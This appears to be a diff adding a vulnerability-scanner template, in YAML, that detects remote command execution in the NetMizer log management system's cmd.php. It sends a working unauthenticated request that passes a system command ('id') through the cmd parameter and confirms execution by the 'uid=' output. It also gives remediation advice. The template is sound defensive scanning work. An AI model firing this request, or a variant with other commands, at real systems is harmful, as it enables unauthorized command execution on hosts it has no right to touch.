@@ -1,0 +1,57 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-awp-netmizer-cmd-rce
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: "/data/manage/cmd.php?cmd=id"
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: "cmd 参数直接作为系统命令执行"
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: |-
+      uid=
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-78
+CvssScore: '9.8'
+Fingerprint: NetMizer日志管理系统
+Lang:
+  - php
+Tags:
+  - rce
+TagStatus: auto
+TagSource: auto
+CvssVector: "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H"
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: NetMizer日志管理系统 cmd.php 远程命令执行漏洞
+    Description: |
+      NetMizer 日志管理系统 /data/manage/cmd.php 的 cmd 参数未做鉴权与过滤，直接作为系统命令执行。
+      判定依据：payload 仅执行 id（只读），响应包含 uid= 输出即证明命令执行。
+      已知边界：Windows 部署（罕见）不命中，边界为 Linux。
+    Solution: |
+      删除 cmd.php 或增加鉴权；对 cmd 参数做白名单校验。
+  en:
+    Name: NetMizer cmd.php Remote Command Execution
+    Description: |
+      The cmd parameter of cmd.php is executed as a system command without authentication. Detection: the payload only runs id; the uid= output proves execution.
+      Known limits: Linux targets only.
+    Solution: |
+      Remove cmd.php or add authentication and whitelisting.
